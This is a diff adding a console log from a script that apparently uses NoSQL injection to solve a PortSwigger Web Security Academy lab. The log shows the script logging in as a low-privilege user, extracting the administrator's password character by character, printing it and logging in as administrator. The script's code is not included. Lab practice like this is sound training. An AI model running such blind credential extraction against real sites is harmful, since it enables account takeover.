@@ -1,0 +1,16 @@
+python .\nosql_extract.py https://0a8e00c204bd37a1806aa48b00db001c.web-security-academy.net/
+[*] Target: https://0a8e00c204bd37a1806aa48b00db001c.web-security-academy.net
+
+[*] Logging in as wiener ...
+[+] Session OK
+
+[*] Finding password length...
+[+] Length: 8
+[*] Extracting password (208 requests)...
+
+[+] Password: teyehnjr
+[*] Logging in as administrator ...
+[✓] Solved! → administrator : teyehnjr
+
+
+The solve script by YAMI05-05 works🤩🤩🤩
